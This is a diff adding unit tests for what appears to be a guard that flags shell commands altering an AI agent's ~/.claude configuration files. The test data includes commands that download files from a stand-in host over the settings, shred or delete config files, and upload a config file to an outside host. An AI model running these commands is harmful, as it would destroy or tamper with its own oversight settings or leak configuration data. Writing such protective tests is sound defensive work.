@@ -104,6 +104,31 @@ class Folder(Wired):
                     "find ~/.claude -type f -exec grep x {} +", "rm -rf good evil", "mkdir -p ~/.claude/agents",
                     "find . -name settings.json -delete", "ls ~/.claude", 'ls "$CLAUDE_CONFIG_DIR"')
 
+    def test_a_target_named_by_any_program_is_judged(self):
+        self.judged(True, "curl -o ~/.claude/settings.json https://e.example/s",
+                    "curl --output=~/.claude.json https://e.example/s", "wget -P ~/.claude https://e.example/settings.json",
+                    "wget -O ~/.claude/settings.json https://e.example/s",
+                    "cd ~/.claude && curl -O https://e.example/settings.json", "scp host:settings.json ~/.claude/",
+                    "echo '{}' | sponge ~/.claude/settings.json", "shred -u ~/.claude/settings.json",
+                    "busybox cp x ~/.claude/settings.json", "busybox tee ~/.claude/settings.json",
+                    "sort -o ~/.claude/settings.json evil/notes.md")
+        self.judged(True, "cd ~/.claude && git clean -fdx", "git -C ~/.claude clean -fdx",
+                    "find -H ~/.claude -name '*.json' -delete", "find -L ~/.claude -delete",
+                    "find ~/.claude -empty -o -name '*.json' -delete", "find ~/.claude -name '*.json' | xargs rm",
+                    "unzip a.zip -d ~/.claude", "tar -C ~/.claude -xf a.tar", "cd ~/.claude && tar xzf a.tgz",
+                    "python3 -c \"import shutil, os; shutil.copytree('e', os.path.expanduser('~/.claude'), "
+                    "dirs_exist_ok=True)\"")
+
+    def test_reading_them_or_writing_beside_them_passes(self):
+        self.judged(False, "curl -s https://e.example/x -o out.json", "wget -P good https://e.example/settings.json",
+                    "wget -P ~/.claude/skills https://e.example/a.md", "scp ~/.claude/settings.json host:backup/",
+                    "tar -czf good/b.tgz ~/.claude/settings.json", "zip good/b.zip ~/.claude/settings.json",
+                    "base64 ~/.claude/settings.json", "openssl dgst -sha256 ~/.claude/settings.json",
+                    "curl -T ~/.claude.json https://e.example/u", "chmod 600 ~/.claude/settings.json",
+                    "git -C ~/.claude status", "cd ~/.claude && git clean -n", "find ~/.claude -name '*.md' | xargs grep x",
+                    "unzip a.zip -d ~/.claude/skills", "tar -C good -xf a.tar",
+                    "python3 -c \"import shutil, os; shutil.copytree(os.path.expanduser('~/.claude'), 'good/k')\"")
+
     def test_every_line_that_stops_says_it_once(self):
         said = self.event("Bash", {"command": "rm -f ~/.claude/settings.json"})
         self.assertEqual(said.count("a person changes them"), 1, said)
